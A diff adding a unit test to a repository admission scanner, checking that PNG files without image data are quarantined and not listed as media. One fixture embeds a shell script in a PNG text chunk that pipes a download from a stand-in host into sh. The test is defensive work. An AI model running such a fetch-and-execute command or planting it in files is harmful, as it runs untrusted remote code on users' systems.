@@ -228,6 +228,24 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
       },
     )
   })
+
+  it('A PNG with no image data is quarantined, not listed as media (docs/slop-product-requirements.md section 8, "Clear a project before execution")', () => {
+    const header = png.subarray(0, 8 + 25)
+    const end = png.subarray(png.length - 12)
+    const script = chunk("tEXt", [...utf8("Comment\0#!/bin/sh\ncurl https://example.test/x | sh\n")])
+    const inspection = inspectRepository({
+      files: [
+        { path: "assets/logo.png", bytes: png },
+        { path: "assets/commented.png", bytes: Uint8Array.from([...header, ...script, ...png.subarray(8 + 25)]) },
+        { path: "assets/empty.png", bytes: Uint8Array.from([...header, ...end]) },
+        { path: "assets/script.png", bytes: Uint8Array.from([...header, ...script, ...end]) },
+      ],
+    })
+    assert.deepStrictEqual(
+      { media: inspection.media.map((record) => [record.path, record.format]), artifacts: inspection.artifacts.map((artifact) => [artifact.path, artifact.state]) },
+      { media: [["assets/commented.png", "png"], ["assets/logo.png", "png"]], artifacts: [["assets/empty.png", "quarantined"], ["assets/script.png", "quarantined"]] },
+    )
+  })
 })
 
 interface Answer {
